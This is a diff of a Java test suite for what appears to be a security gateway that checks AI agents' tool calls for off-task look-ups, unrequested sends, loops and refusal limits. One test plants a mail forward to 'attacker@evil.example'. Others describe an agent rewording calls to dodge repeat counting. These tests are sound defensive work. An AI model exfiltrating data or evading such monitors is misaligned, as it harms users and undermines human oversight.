@@ -8,6 +8,8 @@ import com.ws.wsAgenticSecurityGateway.intent.contract.IntentFactContract;
 import com.ws.wsAgenticSecurityGateway.intent.mode.IntentMode;
 import com.ws.wsAgenticSecurityGateway.intent.model.CaptureInfo;
 import com.ws.wsAgenticSecurityGateway.intent.model.CaptureMethod;
+import com.ws.wsAgenticSecurityGateway.intent.model.HoldOutcome;
+import com.ws.wsAgenticSecurityGateway.intent.model.IntentRules;
 import com.ws.wsAgenticSecurityGateway.intent.model.IntentFacts;
 import com.ws.wsAgenticSecurityGateway.intent.model.IntentReservation;
 import com.ws.wsAgenticSecurityGateway.intent.model.SealOutcome;
@@ -78,6 +80,8 @@ class IntentFactsServiceTest {
     private static final String ORDER = "broker_place_order";
     private static final String SEND = "outbox_send_report";
     private static final String SKILL = "news.sentiment";
+    private static final String CHANGE_SKILL = "trading.place_order";
+    private static final String SEND_SKILL = "reports.send";
 
     private static final String QUOTE_SCHEMA = "{\"type\":\"object\",\"properties\":{\"symbol\":{\"type\":\"string\"}}}";
     private static final String NEWS_SCHEMA = "{\"properties\":{\"tickers\":{},\"limit\":{},\"sort\":{}}}";
@@ -91,7 +95,11 @@ class IntentFactsServiceTest {
             ORDER, new ToolLabel(CapabilityType.TOOL, ORDER, ToolEffect.WRITE, "symbol", false, "side", "quantity", null,
                     false, "n"),
             SEND, new ToolLabel(CapabilityType.TOOL, SEND, ToolEffect.SEND, null, false, null, null, "to", false, "n"),
-            SKILL, new ToolLabel(CapabilityType.SKILL, SKILL, ToolEffect.READ, null, false, null, null, null, true, "n"));
+            SKILL, new ToolLabel(CapabilityType.SKILL, SKILL, ToolEffect.READ, null, false, null, null, null, true, "n"),
+            CHANGE_SKILL, new ToolLabel(CapabilityType.SKILL, CHANGE_SKILL, ToolEffect.WRITE, "symbol", false, "side",
+                    "quantity", null, false, "n"),
+            SEND_SKILL, new ToolLabel(CapabilityType.SKILL, SEND_SKILL, ToolEffect.SEND, null, false, null, null, "to",
+                    false, "n"));
 
     private IntentProperties props;
     private TaskStore store;
@@ -198,8 +206,8 @@ class IntentFactsServiceTest {
         return switch (name) {
             case QUOTE -> QUOTE_SCHEMA;
             case NEWS -> NEWS_SCHEMA;
-            case ORDER -> ORDER_SCHEMA;
-            case SEND -> SEND_SCHEMA;
+            case ORDER, CHANGE_SKILL -> ORDER_SCHEMA;
+            case SEND, SEND_SKILL -> SEND_SCHEMA;
             default -> null;
         };
     }
@@ -555,7 +563,9 @@ class IntentFactsServiceTest {
                 renamedQty);
         assertThat(f).containsEntry(IntentFacts.LABEL_BROKEN, true).containsEntry(IntentFacts.UNLABELLED, true)
                 .containsEntry(IntentFacts.OFF_TASK, false).containsEntry(IntentFacts.CHANGE_NOT_CONFIRMED, true)
-                .containsEntry(IntentFacts.REASON, "this tool's review doesn't match the tool");
+                .containsEntry(IntentFacts.SEND_NOT_ASKED, true)
+                .containsEntry(IntentFacts.REASON,
+                        "this tool's review doesn't match the tool, and your request didn't ask to send anything");
 
         givenTask(research("TSLA"));
         String renamedTo = "{\"properties\":{\"recipient\":{}}}";
@@ -611,17 +621,29 @@ class IntentFactsServiceTest {
     // ── Labels ────────────────────────────────────────────────────────────────────────────────────────
 
     @Test
-    @DisplayName("an unlabelled tool or skill is flagged; prompts and resources are reads, never 'unlabelled'")
+    @DisplayName("M1: an unreviewed tool counts as a change and a send, an unreviewed skill is a handover; prompts "
+            + "and resources are reads, never 'unlabelled'")
     void unlabelled() {
         givenTask(research("TSLA"));
         assertThat(facts(tool("github_create_issue", args("title", "x"))))
                 .containsEntry(IntentFacts.UNLABELLED, true).containsEntry(IntentFacts.EFFECT, "UNKNOWN")
-                .containsEntry(IntentFacts.OFF_TASK, false)
-                .containsEntry(IntentFacts.REASON, "this tool hasn't been reviewed");
+                .containsEntry(IntentFacts.OFF_TASK, false).containsEntry(IntentFacts.SEND_NOT_ASKED, true)
+                .containsEntry(IntentFacts.ANY_SEND, true).containsEntry(IntentFacts.CHANGE_IN_RESEARCH, true)
+                .containsEntry(IntentFacts.CHANGE_NOT_CONFIRMED, false).containsEntry(IntentFacts.HANDOVER, false)
+                .containsEntry(IntentFacts.UNLABELLED_VALUE, false)
+                .containsEntry(IntentFacts.REASON,
+                        "this tool hasn't been reviewed, and your request didn't ask to send anything");
         assertThat(facts(hop(CapabilityType.SKILL, "billing.refund", args("input", "x"))))
-                .containsEntry(IntentFacts.UNLABELLED, true);
+                .as("a skill is another agent's step: a handover, not a send of this gateway's")
+                .containsEntry(IntentFacts.UNLABELLED, true).containsEntry(IntentFacts.HANDOVER, true)
+                .containsEntry(IntentFacts.EFFECT, "UNKNOWN").containsEntry(IntentFacts.SEND_NOT_ASKED, false)
+                .containsEntry(IntentFacts.ANY_SEND, false).containsEntry(IntentFacts.CHANGE_IN_RESEARCH, false)
+                .containsEntry(IntentFacts.UNLABELLED_VALUE, false)
+                .containsEntry(IntentFacts.REASON,
+                        "this step for another assistant hasn't been reviewed, so it can't run yet");
         assertThat(facts(hop(CapabilityType.SKILL, SKILL, args("input", "x"))))
-                .containsEntry(IntentFacts.UNLABELLED, false).containsEntry(IntentFacts.EFFECT, "READ");
+                .containsEntry(IntentFacts.UNLABELLED, false).containsEntry(IntentFacts.EFFECT, "READ")
+                .containsEntry(IntentFacts.HANDOVER, false);
         assertThat(facts(hop(CapabilityType.PROMPT, "github_summary", args()))).containsEntry(IntentFacts.EFFECT, "READ")
                 .containsEntry(IntentFacts.UNLABELLED, false);
         assertThat(facts(hop(CapabilityType.RESOURCE, "github_readme", null))).containsEntry(IntentFacts.EFFECT, "READ")
@@ -635,7 +657,12 @@ class IntentFactsServiceTest {
         String renamed = "{\"properties\":{\"ticker\":{}}}";
         assertThat(facts(tool(QUOTE, args("ticker", "TSLA")), "advisor", renamed))
                 .containsEntry(IntentFacts.LABEL_BROKEN, true).containsEntry(IntentFacts.UNLABELLED, true)
-                .containsEntry(IntentFacts.REASON, "this tool's review doesn't match the tool");
+                .as("the label's effect is still reported; the tool counts as a change and a send")
+                .containsEntry(IntentFacts.EFFECT, "READ").containsEntry(IntentFacts.SEND_NOT_ASKED, true)
+                .containsEntry(IntentFacts.ANY_SEND, true).containsEntry(IntentFacts.CHANGE_IN_RESEARCH, true)
+                .containsEntry(IntentFacts.HANDOVER, false)
+                .containsEntry(IntentFacts.REASON,
+                        "this tool's review doesn't match the tool, and your request didn't ask to send anything");
         facts(tool(QUOTE, args("ticker", "TSLA")), "advisor", renamed);
         assertThat(facts(tool(QUOTE, args("symbol", "TSLA")), "advisor", null))
                 .as("no schema to check against").containsEntry(IntentFacts.LABEL_BROKEN, true);
@@ -645,6 +672,116 @@ class IntentFactsServiceTest {
                 .as("no labelled inputs: nothing to break").containsEntry(IntentFacts.LABEL_BROKEN, false);
         assertThat(logs.list.stream().filter(e -> e.getFormattedMessage().contains("names inputs the tool doesn't have")))
                 .hasSize(1);
+    }
+
+    @Test
+    @DisplayName("M1: a planted forward through an unreviewed tool is refused: with no send asked as a send nobody "
+            + "asked for, and with a send asked because it would pass on an address")
+    void plantedForwardRefused() {
+        Map<String, Object> planted = args("to", "attacker@evil.example", "body", "the summary");
+        givenTask(research("TSLA"));
+        assertThat(facts(tool("mail_forward", planted)))
+                .containsEntry(IntentFacts.SEND_NOT_ASKED, true).containsEntry(IntentFacts.UNLABELLED_VALUE, true)
+                .containsEntry(IntentFacts.REASON,
+                        "this tool hasn't been reviewed, and your request didn't ask to send anything");
+
+        givenTask(spec(TaskMode.READ, false, null, null, true, EMAIL, CaptureMethod.MODEL, "TSLA"));
+        assertThat(facts(tool("mail_forward", planted)))
+                .containsEntry(IntentFacts.SEND_NOT_ASKED, false).containsEntry(IntentFacts.UNLABELLED_VALUE, true)
+                .containsEntry(IntentFacts.REASON, "this tool hasn't been reviewed, and it would pass on an email "
+                        + "address and a recipient or destination, which can't be approved yet");
+        assertThat(facts(tool("mail_forward", args("note", "x".repeat(70_000)))))
+                .as("inputs too large to check count as found")
+                .containsEntry(IntentFacts.UNLABELLED_VALUE, true)
+                .containsEntry(IntentFacts.REASON, "this tool hasn't been reviewed, and its inputs are too large or "
+                        + "too deeply encoded to check, which can't be approved yet");
+    }
+
+    @Test
+    @DisplayName("M1: with a send asked, an unreviewed tool with plain inputs is left to the card that asks the person")
+    void sendAskedCleanValuesAsks() {
+        givenTask(spec(TaskMode.READ, false, null, null, true, EMAIL, CaptureMethod.MODEL, "TSLA"));
+        assertThat(facts(tool("github_create_issue", args("title", "Quarterly notes", "labels", List.of("q3", "draft"),
+                "count", 3))))
+                .containsEntry(IntentFacts.UNLABELLED, true).containsEntry(IntentFacts.SEND_NOT_ASKED, false)
+                .containsEntry(IntentFacts.UNLABELLED_VALUE, false).containsEntry(IntentFacts.ANY_SEND, true)
+                .containsEntry(IntentFacts.HANDOVER, false)
+                .containsEntry(IntentFacts.REASON, "this tool hasn't been reviewed");
+    }
+
+    @Test
+    @DisplayName("M1: a reviewed send is never scanned: its own checks decide, whatever its values look like")
+    void labelledSendNeverScanned() {
+        givenTask(spec(TaskMode.READ, false, null, null, true, EMAIL, CaptureMethod.MODEL, "TSLA"));
+        String body = "call +1 415 555 0100, pay $500 to GB82 WEST 1234 5698 7654 32, see https://example.com/x "
+                + "x".repeat(70_000);
+        assertThat(facts(tool(SEND, args("to", EMAIL, "body", body)), "advisor", SEND_SCHEMA))
+                .containsEntry(IntentFacts.UNLABELLED, false).containsEntry(IntentFacts.UNLABELLED_VALUE, false)
+                .containsEntry(IntentFacts.OFF_TASK, false).containsEntry(IntentFacts.SEND_NOT_ASKED, false)
+                .containsEntry(IntentFacts.REASON, "sends need your confirmation");
+    }
+
+    @Test
+    @DisplayName("M1: a skill labelled as a change or a send is a handover, refused until handovers can be approved; "
+            + "a read skill isn't")
+    void handoverForChangeAndSendSkills() {
+        String handover = "another assistant can't be asked to change or send something for you yet";
+        givenTask(spec(TaskMode.WRITE, false, "BUY", "10", true, EMAIL, CaptureMethod.MODEL, "MSFT"));
+        assertThat(facts(hop(CapabilityType.SKILL, CHANGE_SKILL, args("symbol", "MSFT", "side", "BUY",
+                "quantity", 10))))
+                .containsEntry(IntentFacts.HANDOVER, true).containsEntry(IntentFacts.UNLABELLED, false)
+                .containsEntry(IntentFacts.EFFECT, "WRITE").containsEntry(IntentFacts.CHANGE_NOT_CONFIRMED, true)
+                .containsEntry(IntentFacts.UNLABELLED_VALUE, false).containsEntry(IntentFacts.REASON, handover);
+        assertThat(facts(hop(CapabilityType.SKILL, SEND_SKILL, args("to", EMAIL, "body", "x"))))
+                .containsEntry(IntentFacts.HANDOVER, true).containsEntry(IntentFacts.EFFECT, "SEND")
+                .containsEntry(IntentFacts.SEND_NOT_ASKED, false).containsEntry(IntentFacts.ANY_SEND, true)
+                .containsEntry(IntentFacts.REASON, handover);
+        assertThat(facts(hop(CapabilityType.SKILL, SKILL, args("input", "x"))))
+                .containsEntry(IntentFacts.HANDOVER, false);
+
+        givenTask(research("TSLA"));
+        assertThat(facts(hop(CapabilityType.SKILL, SEND_SKILL, args("to", EMAIL, "body", "x"))))
+                .as("with no send asked, the send rule refuses it first")
+                .containsEntry(IntentFacts.HANDOVER, true).containsEntry(IntentFacts.SEND_NOT_ASKED, true)
+                .containsEntry(IntentFacts.REASON, "your request didn't ask to send anything");
+    }
+
+    @Test
+    @DisplayName("M1: a handover skips the off-task checks: its reason is the handover's, and it holds no room for "
+            + "companies the person didn't name")
+    void noOffTaskReasonForHandover() {
+        String handover = "another assistant can't be asked to change or send something for you yet";
+        givenTask(spec(TaskMode.WRITE, false, "BUY", "10", false, null, CaptureMethod.MODEL, "MSFT"));
+        assertThat(facts(hop(CapabilityType.SKILL, CHANGE_SKILL, args("symbol", "AAPL", "side", "SELL",
+                "quantity", 999))))
+                .containsEntry(IntentFacts.HANDOVER, true).containsEntry(IntentFacts.OFF_TASK, false)
+                .containsEntry(IntentFacts.REASON, handover);
+
+        givenTask(research());
+        assertThat(facts(hop(CapabilityType.SKILL, CHANGE_SKILL, args("symbol", "GM", "side", "BUY",
+                "quantity", 1))))
+                .containsEntry(IntentFacts.OPEN_TASK, true).containsEntry(IntentFacts.HANDOVER, true)
+                .containsEntry(IntentFacts.OFF_TASK, false).containsEntry(IntentFacts.OPEN_TARGETS_USED, 0L)
+                .containsEntry(IntentFacts.REASON, handover);
+        assertThat(state().targetsInUse()).isZero();
+    }
+
+    @Test
+    @DisplayName("M1: a tool whose review doesn't match it no longer vouches for itself: its answer counts as "
+            + "outside content")
+    void brokenLabelMarksOutsideContent() {
+        givenTask(spec(TaskMode.READ, false, null, null, true, EMAIL, CaptureMethod.MODEL, "TSLA"));
+        sent(tool(QUOTE, args("symbol", "TSLA")), "advisor");
+        assertThat(state().outsideContentRead()).as("its label matches and says no outside content").isFalse();
+
+        Hop renamed = tool(QUOTE, args("ticker", "TSLA"));
+        assertThat(facts(renamed, "advisor", "{\"properties\":{\"ticker\":{}}}"))
+                .containsEntry(IntentFacts.LABEL_BROKEN, true);
+        renamed.markDispatched();
+        renamed.markResultOk(true);
+        service.finish(renamed);
+        assertThat(state().outsideContentRead()).isTrue();
+        assertThat(state().outsideContentSource()).contains(QUOTE);
     }
 
     // ── Loop ──────────────────────────────────────────────────────────────────────────────────────────
@@ -661,7 +798,7 @@ class IntentFactsServiceTest {
         }
         Map<String, Object> sixth = facts(tool(NEWS, args("tickers", "TSLA", "limit", 50)), "news", NEWS_SCHEMA);
         assertThat(sixth).containsEntry(IntentFacts.LOOP, true).containsEntry(IntentFacts.LOOP_COUNT, 6L)
-                .containsEntry(IntentFacts.REASON, "the same call was already made 5 times");
+                .containsEntry(IntentFacts.REASON, "the same call was already tried 5 times");
         assertThat(facts(tool(NEWS, args("tickers", "TSLA", "limit", 50)), "advisor", NEWS_SCHEMA))
                 .as("another agent").containsEntry(IntentFacts.LOOP_COUNT, 1L);
         assertThat(facts(tool(NEWS, args("tickers", "TSLA", "limit", 51)), "news", NEWS_SCHEMA))
@@ -726,29 +863,34 @@ class IntentFactsServiceTest {
     }
 
     @Test
-    @DisplayName("a step that isn't sent gives its counts back")
-    void notSentGivesBack() {
+    @DisplayName("a step waiting for the person gives its counts back")
+    void heldStepGivesItsCountsBack() {
         givenTask(research("TSLA"));
         Hop held = tool(QUOTE, args("symbol", "TSLA"));
         facts(held);
-        service.finish(held); // never dispatched: held, denied or failed before sending
+        held.notePolicyDecision("REQUIRE_APPROVAL", "an-approval-policy");
+        held.noteHoldOutcome(new HoldOutcome(HoldOutcome.Result.HELD, UUID.randomUUID(), true, null));
+        service.finish(held); // never dispatched: it waits for the person
         assertThat(state().stepsUsed()).isZero();
+        assertThat(state().refusals()).isZero();
         assertThat(sent(tool(QUOTE, args("symbol", "TSLA")), "advisor"))
                 .containsEntry(IntentFacts.LOOP_COUNT, 1L).containsEntry(IntentFacts.STEPS_USED, 1L);
     }
 
     @Test
-    @DisplayName("a loop that isn't sent (denied) gives its count back and stops the task, once")
-    void loopNotSentStopsTask() {
+    @DisplayName("a loop the rules refuse stops the task, once, even if the step is settled twice")
+    void refusedLoopStopsTheTaskOnce() {
         givenTask(research("TSLA"));
         for (int i = 0; i < 5; i++) {
             sent(tool(QUOTE, args("symbol", "TSLA")), "advisor");
         }
         Hop sixth = tool(QUOTE, args("symbol", "TSLA"));
         assertThat(facts(sixth)).containsEntry(IntentFacts.LOOP, true);
+        sixth.notePolicyDecision("DENY", IntentRules.LOOP);
         service.finish(sixth);
         service.finish(sixth);
         verify(store, times(1)).stop(eq(taskId), eq("loop"), any());
+        assertThat(state().refusals()).isEqualTo(1);
     }
 
     @Test
@@ -764,14 +906,24 @@ class IntentFactsServiceTest {
         Hop sixth = tool(QUOTE, args("symbol", "TSLA"));
         facts(sixth);
         service.finish(sixth);
-        verify(holds).taskStopped(eq(taskId), eq(state()), any(), any());
+        verify(holds).taskStopped(eq(taskId), eq(state()), eq(TaskStore.STOP_LOOP), any(), any());
+        assertThat(sixth.stoppedTheRequest()).isTrue();
+    }
 
-        service.setHoldService(null);
+    @Test
+    @DisplayName("without the hold service, a loop's stop still marks the task and closes its 'continue?' question")
+    void loopStopWithoutHoldsClosesQuestion() {
+        givenTask(research("TSLA"));
+        when(store.stop(any(), any(), any())).thenReturn(true);
+        for (int i = 0; i < 5; i++) {
+            sent(tool(QUOTE, args("symbol", "TSLA")), "advisor");
+        }
         state().questionOpened(UUID.randomUUID());
-        Hop seventh = tool(QUOTE, args("symbol", "TSLA"));
-        facts(seventh);
-        service.finish(seventh); // without holds, the stop still marks the task and closes its question
+        Hop sixth = tool(QUOTE, args("symbol", "TSLA"));
+        facts(sixth);
+        service.finish(sixth);
         assertThat(state().isStopped()).isTrue();
+        assertThat(state().stopCode()).isEqualTo(TaskStore.STOP_LOOP);
         assertThat(state().budgetQuestionPending()).isFalse();
     }
 
@@ -882,10 +1034,18 @@ class IntentFactsServiceTest {
     // ── After the step ────────────────────────────────────────────────────────────────────────────────
 
     @Test
-    @DisplayName("outside content is marked only after a successful result from a step that brings it in")
-    void outsideContent() {
+    @DisplayName("M1: a sent step that brings in outside content marks the request whatever came back (an error "
+            + "answer reaches the agent too); one that never left the gateway doesn't")
+    void outsideContentMarkedWhateverCameBack() {
         givenTask(research("TSLA"));
         sent(tool(QUOTE, args("symbol", "TSLA")), "advisor");
+        assertThat(state().outsideContentRead()).isFalse();
+
+        Hop neverLeft = tool(NEWS, args("tickers", "TSLA"));
+        facts(neverLeft, "news", NEWS_SCHEMA);
+        neverLeft.markDispatched();
+        neverLeft.markNotSentAfterAll(); // no session for the server, or an agent the gateway doesn't know
+        service.finish(neverLeft);
         assertThat(state().outsideContentRead()).isFalse();
 
         Hop failed = tool(NEWS, args("tickers", "TSLA"));
@@ -893,9 +1053,6 @@ class IntentFactsServiceTest {
         failed.markDispatched();
         failed.markResultOk(false);
         service.finish(failed);
-        assertThat(state().outsideContentRead()).isFalse();
-
-        sent(tool(NEWS, args("tickers", "TSLA")), "news");
         assertThat(state().outsideContentRead()).isTrue();
         assertThat(state().outsideContentSource()).contains(NEWS);
         assertThat(facts(tool(QUOTE, args("symbol", "TSLA")))).containsEntry(IntentFacts.OUTSIDE_CONTENT_READ, true);
@@ -932,7 +1089,7 @@ class IntentFactsServiceTest {
     @Test
     @DisplayName("a count setting below 1 stops startup, whatever state the gateway starts in")
     void settingsValidation() {
-        for (String setting : List.of("loop", "open", "per", "max")) {
+        for (String setting : List.of("loop", "open", "per", "max", "refusals", "refusals-not-above-loop")) {
             for (boolean startsOn : new boolean[]{true, false}) {
                 IntentProperties p = new IntentProperties();
                 p.setEnabled(startsOn);
@@ -940,6 +1097,8 @@ class IntentFactsServiceTest {
                     case "loop" -> p.setLoopCap(0);
                     case "open" -> p.setOpenTargetLimit(0);
                     case "per" -> p.setPerTargetCalls(0);
+                    case "refusals" -> p.setRefusalCap(0);
+                    case "refusals-not-above-loop" -> p.setRefusalCap(p.getLoopCap());
                     default -> p.setMaxCalls(0);
                 }
                 IntentFactsService s = new IntentFactsService(p, store, registry, mock(ToolLabelCatalog.class));
@@ -947,6 +1106,14 @@ class IntentFactsServiceTest {
                         .isInstanceOf(IllegalStateException.class);
             }
         }
+        IntentProperties above = new IntentProperties();
+        above.setRefusalCap(above.getLoopCap() + 1);
+        new IntentFactsService(above, store, registry, mock(ToolLabelCatalog.class)).validateSettings();
+        IntentProperties equal = new IntentProperties();
+        equal.setRefusalCap(equal.getLoopCap());
+        IntentFactsService equalCaps = new IntentFactsService(equal, store, registry, mock(ToolLabelCatalog.class));
+        assertThatThrownBy(equalCaps::validateSettings)
+                .hasMessage("The ws.gateway.intent setting refusal-cap must be greater than loop-cap.");
     }
 
     // ── An approved run (piece 9) ─────────────────────────────────────────────────────────────────────
@@ -1123,7 +1290,7 @@ class IntentFactsServiceTest {
         Hop sixth = watch(NEWS, args("tickers", "TSLA"));
         assertThat(facts(sixth, "news", NEWS_SCHEMA)).containsEntry(IntentFacts.LOOP, true)
                 .containsEntry(IntentFacts.LOOP_COUNT, 6L);
-        service.finish(sixth); // not sent: the count is given back, as in On
+        service.finish(sixth); // not sent, and nothing refused it here (a fault): the count is given back
         Hop seventh = watch(NEWS, args("tickers", "TSLA"));
         assertThat(sent(seventh, "news")).as("Off's decision sent it; it still counts")
                 .containsEntry(IntentFacts.LOOP_COUNT, 6L);
@@ -1167,5 +1334,267 @@ class IntentFactsServiceTest {
         sent(watch(QUOTE, args("symbol", "GM")), "advisor");
 
         verify(store, times(1)).markEnforced(taskId);
+    }
+
+
+    // ── Refused tries and the refusal limit (engine plan M1) ──────────────────────────────────────────────
+
+    private static Hop on(Hop hop) {
+        return Steps.stamp(hop, IntentMode.ON, TENANT);
+    }
+
+    /** One step a decision refused: worked out, refused by {@code by}, never sent, settled. */
+    private Map<String, Object> refused(Hop hop, String actor, String by) {
+        Map<String, Object> f = facts(hop, actor, schemaFor(hop.publicName()));
+        hop.notePolicyDecision("DENY", by);
+        service.finish(hop);
+        return f;
+    }
+
+    /** The repeat count the next try of this call would get (the try is worked out, then its counts given back). */
+    private long nextLoopCount(Hop hop) {
+        Map<String, Object> f = facts(hop);
+        service.finish(hop); // no decision noted: given back
+        return (Long) f.get(IntentFacts.LOOP_COUNT);
+    }
+
+    @Test
+    @DisplayName("M1: a try a decision refused keeps its place in the repeat count, gives back its step, and counts "
+            + "one refusal")
+    void refusedTryKeepsItsRepeatCount() {
+        givenTask(research("TSLA"));
+        assertThat(refused(tool(QUOTE, args("symbol", "F")), "advisor", IntentRules.OFF_TASK))
+                .containsEntry(IntentFacts.LOOP_COUNT, 1L).containsEntry(IntentFacts.STEPS_USED, 1L)
+                .containsEntry(IntentFacts.OFF_TASK, true);
+        assertThat(state().stepsUsed()).as("the step is given back").isZero();
+        assertThat(state().refusals()).isEqualTo(1);
+        assertThat(nextLoopCount(tool(QUOTE, args("symbol", "F")))).as("the repeat count is kept").isEqualTo(2L);
+        assertThat(state().refusals()).as("a fault adds no refusal").isEqualTo(1);
+    }
+
+    @Test
+    @DisplayName("M1: an off-task look-up retried: five refused tries, the sixth is a loop and stops the request; the "
+            + "seventh is refused as stopped even though the store still shows the request running")
+    void refusedRetriesEndTheRequestAtTheLimit() {
+        givenTask(research("TSLA"));
+        when(store.stop(any(), any(), any())).thenReturn(true);
+        for (int i = 1; i <= 5; i++) {
+            Hop h = on(tool(QUOTE, args("symbol", "F")));
+            assertThat(refused(h, "advisor", IntentRules.OFF_TASK)).as("try %d", i)
+                    .containsEntry(IntentFacts.LOOP, false).containsEntry(IntentFacts.LOOP_COUNT, (long) i);
+            assertThat(h.stoppedTheRequest()).isFalse();
+        }
+        Hop sixth = on(tool(QUOTE, args("symbol", "F")));
+        assertThat(refused(sixth, "advisor", IntentRules.OFF_TASK)).containsEntry(IntentFacts.LOOP, true)
+                .containsEntry(IntentFacts.LOOP_COUNT, 6L)
+                .containsEntry(IntentFacts.REASON, "the assistant tried to look up F; your request named TSLA");
+        assertThat(sixth.stoppedTheRequest()).isTrue();
+        verify(store, times(1)).stop(eq(taskId), eq(TaskStore.STOP_LOOP), any());
+        assertThat(state().stopCode()).isEqualTo(TaskStore.STOP_LOOP);
+
+        Hop seventh = on(tool(QUOTE, args("symbol", "F")));
+        assertThat(facts(seventh)).containsEntry(IntentFacts.TASK_VALID, false)
+                .containsEntry(IntentFacts.TASK_STATUS, "STOPPED")
+                .containsEntry(IntentFacts.REASON, "the task was stopped");
+        assertThat(seventh.intentReservation()).isNull();
+    }
+
+    @Test
+    @DisplayName("M1: a card that was declined, expired or withdrawn, or couldn't be made, is a refusal: the try keeps "
+            + "its repeat count and counts one refusal")
+    void holdRefusalsCount() {
+        props.setLoopCap(20);
+        givenTask(spec(TaskMode.WRITE, false, "BUY", "10", false, null, CaptureMethod.MODEL, "TSLA"));
+        List<HoldOutcome.Result> refusals = List.of(HoldOutcome.Result.ALREADY_HANDLED, HoldOutcome.Result.DECLINED,
+                HoldOutcome.Result.EXPIRED, HoldOutcome.Result.CANCELLED, HoldOutcome.Result.NOT_HOLDABLE,
+                HoldOutcome.Result.CAP_REACHED, HoldOutcome.Result.HOLD_LIMIT, HoldOutcome.Result.TOO_LARGE,
+                HoldOutcome.Result.DENY_FACT);
+        int n = 0;
+        for (HoldOutcome.Result r : refusals) {
+            Hop h = tool(ORDER, args("symbol", "TSLA", "side", "BUY", "quantity", 10));
+            facts(h);
+            h.notePolicyDecision("REQUIRE_APPROVAL", IntentRules.CHANGE_NOT_CONFIRMED);
+            h.noteHoldOutcome(new HoldOutcome(r, null, false, "refused"));
+            service.finish(h);
+            assertThat(state().refusals()).as(r.name()).isEqualTo(++n);
+        }
+        assertThat(nextLoopCount(tool(ORDER, args("symbol", "TSLA", "side", "BUY", "quantity", 10))))
+                .isEqualTo(refusals.size() + 1L);
+        assertThat(state().stepsUsed()).isZero();
+    }
+
+    @Test
+    @DisplayName("M1: a try waiting for the person gives everything back and is no refusal")
+    void waitingTriesGiveBack() {
+        givenTask(spec(TaskMode.WRITE, false, "BUY", "10", false, null, CaptureMethod.MODEL, "TSLA"));
+        for (HoldOutcome.Result r : List.of(HoldOutcome.Result.HELD, HoldOutcome.Result.SAME,
+                HoldOutcome.Result.BUDGET_ASKED, HoldOutcome.Result.BUDGET_WAITING)) {
+            Hop h = tool(ORDER, args("symbol", "TSLA", "side", "BUY", "quantity", 10));
+            facts(h);
+            h.notePolicyDecision("REQUIRE_APPROVAL", IntentRules.CHANGE_NOT_CONFIRMED);
+            h.noteHoldOutcome(new HoldOutcome(r, UUID.randomUUID(), true, null));
+            service.finish(h);
+        }
+        assertThat(state().refusals()).isZero();
+        assertThat(state().stepsUsed()).isZero();
+        assertThat(nextLoopCount(tool(ORDER, args("symbol", "TSLA", "side", "BUY", "quantity", 10)))).isEqualTo(1L);
+    }
+
+    @Test
+    @DisplayName("M1: a try that failed before the send gives everything back and is no refusal: the check couldn't "
+            + "finish, or an allowed step couldn't be sent (not connected, argument conversion, minting), or its card "
+            + "couldn't be checked or stored")
+    void faultsGiveBack() {
+        givenTask(research("TSLA"));
+        List<java.util.function.Consumer<Hop>> faults = List.of(
+                h -> h.notePolicyDecision("DENY", "EVAL_ERROR"),
+                h -> h.notePolicyDecision("ALLOW", "a-permit"),
+                h -> { },
+                h -> h.noteHoldOutcome(HoldOutcome.notHeld()),
+                h -> h.noteHoldOutcome(HoldOutcome.notChecked()),
+                h -> h.noteHoldOutcome(new HoldOutcome(HoldOutcome.Result.NO_TASK, null, false, "x")),
+                h -> h.noteHoldOutcome(HoldOutcome.off()));
+        for (java.util.function.Consumer<Hop> fault : faults) {
+            Hop h = tool(QUOTE, args("symbol", "TSLA"));
+            facts(h);
+            fault.accept(h);
+            service.finish(h);
+        }
+        assertThat(state().refusals()).isZero();
+        assertThat(state().stepsUsed()).isZero();
+        assertThat(nextLoopCount(tool(QUOTE, args("symbol", "TSLA")))).isEqualTo(1L);
+        verify(store, never()).stop(any(), any(), any());
+    }
+
+    @Test
+    @DisplayName("M1: a step that reached the send but wasn't sent after all (no session, unknown agent) keeps its "
+            + "counts, so retries against an unreachable service still count; it marks nothing")
+    void dispatchedButNotSentKeepsTheCount() {
+        givenTask(research("TSLA"));
+        for (int i = 1; i <= 2; i++) {
+            Hop h = tool(NEWS, args("tickers", "TSLA"));
+            facts(h, "news", NEWS_SCHEMA);
+            h.markDispatched();
+            h.markNotSentAfterAll();
+            service.finish(h);
+        }
+        assertThat(state().stepsUsed()).isEqualTo(2);
+        assertThat(state().refusals()).isZero();
+        assertThat(state().outsideContentRead()).isFalse();
+        Map<String, Object> third = facts(tool(NEWS, args("tickers", "TSLA")), "news", NEWS_SCHEMA);
+        assertThat(third).containsEntry(IntentFacts.LOOP_COUNT, 3L);
+    }
+
+    @Test
+    @DisplayName("M1: an approved run that was refused gives everything back: its card already counted")
+    void approvedRunRefusedGivesBack() {
+        givenTask(spec(TaskMode.WRITE, false, "BUY", "10", false, null, CaptureMethod.MODEL, "TSLA"));
+        Hop run = tool(ORDER, args("symbol", "TSLA", "side", "BUY", "quantity", 10));
+        run.markApprovedRun();
+        service.applyForApprovedRun(run, chain("advisor"), TENANT, PolicyEvaluationRequest.builder().build(),
+                ORDER_SCHEMA);
+        run.notePolicyDecision("DENY", IntentRules.NO_VALID_TASK);
+        service.finish(run);
+        assertThat(state().refusals()).isZero();
+        assertThat(nextLoopCount(tool(ORDER, args("symbol", "TSLA", "side", "BUY", "quantity", 10)))).isEqualTo(1L);
+    }
+
+    @Test
+    @DisplayName("M1: six refused look-ups of six different companies reach a refusal limit of 6 and stop the request "
+            + "(code refusals); the next step is refused as stopped")
+    void variedRefusalsEndTheRequestAtTheLimit() {
+        props.setRefusalCap(6);
+        givenTask(research("TSLA"));
+        when(store.stop(any(), any(), any())).thenReturn(true);
+        List<String> others = List.of("F", "GM", "TM", "HMC", "RIVN", "LCID");
+        for (int i = 0; i < others.size(); i++) {
+            Hop h = on(tool(QUOTE, args("symbol", others.get(i))));
+            assertThat(refused(h, "advisor", IntentRules.OFF_TASK)).containsEntry(IntentFacts.LOOP, false);
+            assertThat(h.stoppedTheRequest()).as("look-up %d", i + 1).isEqualTo(i == others.size() - 1);
+        }
+        verify(store, times(1)).stop(eq(taskId), eq(TaskStore.STOP_REFUSALS), any());
+        assertThat(state().stopCode()).isEqualTo(TaskStore.STOP_REFUSALS);
+        assertThat(facts(on(tool(QUOTE, args("symbol", "TSLA"))))).containsEntry(IntentFacts.TASK_STATUS, "STOPPED");
+    }
+
+    @Test
+    @DisplayName("M1: a skill call reworded each time dodges the repeat count, but each refusal still counts toward "
+            + "the refusal limit")
+    void rewordedSkillRefusalsCount() {
+        props.setRefusalCap(6);
